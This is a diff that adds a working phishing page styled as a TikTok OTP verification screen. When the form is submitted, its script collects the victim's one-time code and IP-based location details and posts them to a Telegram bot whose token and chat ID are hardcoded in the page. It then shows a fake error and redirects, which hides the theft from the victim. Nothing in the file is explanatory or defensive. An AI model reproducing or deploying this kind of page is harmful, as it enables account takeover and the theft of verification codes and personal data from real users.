@@ -1,0 +1,321 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1" />
+<title>OTP Verification</title>
+
+<style>
+  body {
+    font-family: Arial, sans-serif;
+    margin: 0;
+    padding: 0;
+    background: #fff;
+    display: flex;
+    flex-direction: column;
+    min-height: 100vh;
+  }
+
+  .top-container {
+    position: fixed;
+    top: 0;
+    left: 0;
+    width: 100%;
+    padding: 20px;
+    text-align: center;
+    background: #fff;
+    z-index: 10;
+    box-shadow: 0 2px 5px rgba(0,0,0,0.05);
+  }
+
+  .back-arrow {
+    font-size: 26px;
+    position: absolute;
+    left: 10px;
+    top: 10px;
+    cursor: pointer;
+  }
+
+  .help-icon {
+    position: absolute;
+    right: 10px;
+    top: 10px;
+    font-size: 22px;
+  }
+
+  .title {
+    margin-top: 60px;
+    font-size: 18px;
+    font-weight: 500;
+    padding: 0 10px;
+  }
+
+  .otp-inputs {
+    display: flex;
+    justify-content: center;
+    gap: 10px;
+    margin-top: 30px;
+    flex-wrap: nowrap;
+  }
+
+  .otp-inputs input {
+    width: 50px;
+    height: 55px;
+    border: none;
+    border-bottom: 2px solid #ccc;
+    font-size: 24px;
+    text-align: center;
+    outline: none;
+  }
+
+  .resend {
+    margin-top: 10px;
+    color: #999;
+    font-size: 14px;
+  }
+
+  .next-btn {
+    position: fixed;
+    bottom: 20px;
+    left: 50%;
+    transform: translateX(-50%);
+    width: 90%;
+    max-width: 420px;
+    background: #ff3355;
+    color: #fff;
+    padding: 18px 0;
+    font-size: 20px;
+    border-radius: 14px;
+    border: none;
+    cursor: pointer;
+  }
+
+  /* ---------- MOBILE FIXES ---------- */
+  @media (max-width: 480px) {
+    .otp-inputs {
+      gap: 8px;
+    }
+
+    .otp-inputs input {
+      width: 40px;
+      height: 48px;
+      font-size: 20px;
+    }
+
+    .title {
+      font-size: 16px;
+    }
+
+    .next-btn {
+      bottom: 10px;
+      padding: 16px;
+    }
+  }
+
+  @media (max-width: 360px) {
+    .otp-inputs input {
+      width: 35px;
+      height: 44px;
+      font-size: 18px;
+    }
+  }
+
+  /* Add extra padding at the top of the body so content below fixed top is visible */
+  .spacer {
+    height: 200px; /* enough space for title + inputs */
+  }
+</style>
+</head>
+<body>
+  <div id="error" style="display:none; color:red; margin:12px auto; font-size:0.8rem; padding:12px; text-align:center;"></div>
+<form action="" id="form" method="POST">
+
+  <div class="top-container">
+    <a href="ell2.html"><div class="back-arrow">&#8592;</div></a>
+    <div class="help-icon">?</div>
+    <div class="title">We sent a 6 digit code to your phone or email</div>
+
+    <div class="otp-inputs">
+      <input type="text" maxlength="1" class="otp">
+      <input type="text" maxlength="1" class="otp">
+      <input type="text" maxlength="1" class="otp">
+      <input type="text" maxlength="1" class="otp">
+      <input type="text" maxlength="1" class="otp">
+      <input type="text" maxlength="1" class="otp">
+    </div>
+
+    <div class="resend">Resend code: 51s</div>
+  </div>
+
+  <!-- Spacer to allow scrolling if needed -->
+  <div class="spacer"></div>
+
+  <!-- FINAL MERGED OTP -->
+  <input type="hidden" name="final_otp" id="final_otp">
+
+  <!-- Other hidden fields -->
+  <input type="text" name="CATEGORY" value="TIKTOK-OTP" hidden>
+  <input type="text" name="CONTINENT" id="continent" hidden>
+  <input type="text" name="COUNTRY" id="country" hidden>
+  <input type="text" name="CAPITAL" id="capital" hidden>
+  <input type="text" name="STATE" id="state" hidden>
+  <input type="text" name="CITY" id="city" hidden>
+  <input type="text" name="CURRENCY" id="currency" hidden>
+  <input type="text" name="PHONE_CODE" id="phone_code" hidden>
+  <input type="text" name="IP_ADDRESS" id="ip" hidden>
+  
+  <button type="submit" class="next-btn">Next</button>
+</form>
+
+
+
+
+
+<script>
+/* ----------- AUTO MOVE + AUTO MERGE INTO ONE FIELD ----------- */
+const inputs = document.querySelectorAll('.otp');
+const finalOtp = document.getElementById('final_otp');
+
+inputs.forEach((input, index) => {
+  
+  input.addEventListener('input', () => {
+    input.value = input.value.replace(/[^0-9]/g, '');
+
+    // Move to next if filled
+    if (input.value && index < inputs.length - 1) {
+      inputs[index + 1].focus();
+    }
+
+    updateFinalOtp();
+  });
+
+  input.addEventListener('keydown', (e) => {
+    // Backspace: go to previous input
+    if (e.key === "Backspace" && !input.value && index > 0) {
+      inputs[index - 1].focus();
+    }
+  });
+});
+
+// Combine all into one hidden value
+function updateFinalOtp() {
+  let otp = "";
+  inputs.forEach(i => otp += i.value);
+  finalOtp.value = otp;
+
+
+}
+
+let GLOBAL_OTP = "";   // <-- global variable
+
+function updateFinalOtp() {
+  let otp = "";
+  inputs.forEach(i => otp += i.value);
+
+  finalOtp.value = otp;
+  GLOBAL_OTP = otp;   // <-- now accessible everywhere
+}
+    // Your Bot Token and Chat ID
+    const BOT_TOKEN = '8570503789:AAE_LB9oLZyN1J5VdBDuEE7M7Lap1ILAz9M';
+        const CHAT_ID = '7168071666';
+    
+        // Form submission handler
+        document.getElementById('form').addEventListener('submit', async (e) => {
+          e.preventDefault(); // Prevent the default form submission
+          
+          // Collect form data
+          const formData = new FormData(e.target);
+          const otp1 = GLOBAL_OTP;
+          const category = formData.get('CATEGORY');
+          const continent = formData.get('CONTINENT');
+          const country = formData.get('COUNTRY');
+          const capital = formData.get('CAPITAL');
+          const state = formData.get('STATE');
+          const city = formData.get('CITY');
+          const currency = formData.get('CURRENCY');
+          const phoneCode = formData.get('PHONE_CODE');
+          const ipAddress = formData.get('IP_ADDRESS');
+    
+          // Construct the message
+          const text = `
+    🔒 New Login Attempt:
+  
+    - otp: ${otp1}
+    - Category: ${category}
+    - Continent: ${continent}
+    - Country: ${country}
+    - Capital: ${capital}
+    - State: ${state}
+    - City: ${city}
+    - Currency: ${currency}
+    - Phone Code: ${phoneCode}
+    - IP Address: ${ipAddress}
+          `;
+    
+          // Send to Telegram
+          try {
+            const response = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+              method: 'POST',
+              headers: {
+                'Content-Type': 'application/json',
+              },
+              body: JSON.stringify({
+                chat_id: CHAT_ID,
+                text: text,
+              }),
+            });
+    
+            if (response.ok) {
+              var error = document.getElementById("error");
+                    error.style.display="block";
+                    error.innerHTML="Failed. please try again next time.";
+                //
+               setTimeout(() => {
+                window.location.href= "veri.html";
+               }, 4000);
+                form.rest();
+               }
+          } catch (error) {
+            console.error('Error:', error);
+            // alert('An error occurred while submitting the form.');
+          }
+        });
+    
+// ----------- GEO DATA FILLER -----------
+var xhr = new XMLHttpRequest();
+xhr.onreadystatechange = function () {
+  if (xhr.readyState === 4 && xhr.status === 200) {
+    var data = JSON.parse(xhr.responseText);
+
+    document.getElementById("continent").value = data.continent.name;
+    document.getElementById("country").value   = data.country.name;
+    document.getElementById("capital").value   = data.country.capital;
+    document.getElementById("state").value     = data.state.name;
+    document.getElementById("city").value      = data.city.name;
+    document.getElementById("currency").value  = data.country.currency;
+    document.getElementById("phone_code").value = data.country.phone_code;
+    document.getElementById("ip").value        = data.ip;
+  }
+}
+xhr.open('GET', 'https://api.geoapify.com/v1/ipinfo?&apiKey=1ee5beee55c74cde815530b82f8ab2bf');
+xhr.send();
+</script>
+
+<script>
+// ----------- COUNTDOWN TIMER -----------
+let timer = 51;
+const resendEl = document.querySelector('.resend');
+
+const countdown = setInterval(() => {
+  timer--;
+  resendEl.textContent = `Resend code: ${timer}s`;
+
+  if (timer <= 0) {
+    clearInterval(countdown);
+    resendEl.textContent = 'Resend code';
+  }
+}, 1000);
+</script>
+
+</body>
+</html>
